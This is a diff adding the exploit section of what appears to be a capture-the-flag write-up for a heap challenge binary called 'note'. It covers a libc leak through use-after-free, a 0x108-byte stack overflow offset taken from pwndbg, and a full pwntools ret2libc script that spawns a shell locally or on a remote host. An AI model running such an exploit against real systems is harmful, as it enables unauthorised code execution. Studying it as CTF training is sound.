@@ -120,3 +120,155 @@ void delete_note()
 ```
 
 There is no check in delete and free, meaning we can double free / read the freed chunk.
+
+Since we can read from a freed unsorted bin chunk, it gives us a libc leak.
+
+Additionally, in `read_note` there is a buffer overflow vulnerability where we can read more than `256` bytes into the local variable `dest`.
+
+So our exploit will be:
+1. Get libc leak from allocate --> free --> read
+2. Allocate note again containing our ROP payload
+3. Call read_note to `memcpy` into `dest` and ret2libc
+
+Viewing offset of return address from input:
+```
+pwndbg> stack 50
+00:0000│ rsp 0x7fffffffd8f0 ◂— 0x7fffff000a38 /* '8\n' */
+01:0008│-108 0x7fffffffd8f8 ◂— 0
+02:0010│-100 0x7fffffffd900 ◂— 'AAAAAAAA'
+...
+22:0110│ rbp 0x7fffffffda00 —▸ 0x7fffffffda20 ◂— 1
+23:0118│+008 0x7fffffffda08 —▸ 0x55555555543d (main+109) ◂— jmp main+121
+24:0120│+010 0x7fffffffda10 ◂— 0
+...
+pwndbg> p/x 0x7fffffffda08 - 0x7fffffffd900
+$1 = 0x108
+```
+
+Payload:
+```python
+rop = ROP(libc)
+pop_rsi = rop.find_gadget(["pop rsi", "ret"])[0]
+pop_rdi = rop.find_gadget(["pop rdi", "ret"])[0]
+ret = rop.find_gadget(["ret"])[0]
+binsh = next(libc.search(b"/bin/sh"))
+
+payload = b"\x00" * 0x108
+payload += p64(ret)
+payload += p64(pop_rsi)
+payload += p64(0)
+payload += p64(pop_rdi)
+payload += p64(binsh)
+payload += p64(libc.sym.system)
+```
+
+Full script:
+```python
+from pwn import *
+# Binary filename
+exe = './note'
+
+# Allows you to switch between local/GDB/remote from terminal
+def start(argv=[], *a, **kw):
+    if args.GDB:  # Set GDBscript below
+        context.terminal = ["tmux", "splitw", "-h"]
+        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
+    elif args.REMOTE:  # ('server', 'port')
+        return remote(sys.argv[1], sys.argv[2], *a, **kw)
+    else:  # Run locally
+        return process([exe] + argv, *a, **kw)
+
+sla = lambda a, b: io.sendlineafter(a, b)
+sa = lambda a, b: io.sendafter(a, b)
+sl = lambda a: io.sendline(a)
+s = lambda a: io.send(a)
+rl = lambda: io.recvline()
+ru = lambda a: io.recvuntil(a)
+rn = lambda a: io.recvn(a)
+uu32 = lambda data: u32(data.ljust(4, b'\x00'))
+uu64 = lambda data: u64(data.ljust(8, b'\x00'))
+
+# Specify GDB script here (breakpoints etc)
+gdbscript = '''
+init-pwndbg
+brva 0x12D8
+brva 0x13A8
+continue
+'''.format(**locals())
+
+# This will automatically get context arch, bits, os etc
+elf = context.binary = ELF(exe, checksec=False)
+# Change logging level to help with debugging (error/warning/info/debug)
+context.log_level = 'debug'
+
+# ===========================================================
+#                    EXPLOIT GOES HERE
+# ===========================================================
+
+# Lib-C library, can use pwninit/patchelf to patch binary
+libc = elf.libc
+# ld = ELF("./ld-2.27.so")
+
+io = start()
+
+# change token as needed
+token = b">"
+
+# helper functions
+def malloc(data):
+    sla(token, b"1")
+    if len(data) < 0x600:
+        sla(token, data)
+    else:
+        sa(token, data)
+    return
+ 
+def free():
+    sla(token, b"2")
+ 
+def puts(size):
+    sla(token, b"3")
+    sla(token, str(size).encode())
+    ru(b"stored:\n")
+    return ru(b"\nRead!")[:-6]
+ 
+def read(idx, data):
+    sla(token, b"read")
+    sla(b"Index: ", str(idx).encode())
+    # sla(b"Size: ", str(len(data)).encode())
+    sleep(0.1)
+    io.send(data)
+
+def mangle_ptr(ptr, key):
+    return ptr ^ key
+
+# write code here
+malloc(b"A"*0x20)
+
+free()
+libc_leak = uu64(puts(0x20)[:8])
+libc.address = libc_leak - 0x1e5b20
+info(f"Libc leak: {hex(libc_leak)}")
+info(f"Libc base: {hex(libc.address)}")
+
+rop = ROP(libc)
+pop_rsi = rop.find_gadget(["pop rsi", "ret"])[0]
+pop_rdi = rop.find_gadget(["pop rdi", "ret"])[0]
+ret = rop.find_gadget(["ret"])[0]
+binsh = next(libc.search(b"/bin/sh"))
+
+payload = b"\x00" * 0x108
+payload += p64(ret)
+payload += p64(pop_rsi)
+payload += p64(0)
+payload += p64(pop_rdi)
+payload += p64(binsh)
+payload += p64(libc.sym.system)
+
+malloc(payload)
+puts(len(payload))
+
+
+# Got shell?
+io.interactive()
+```
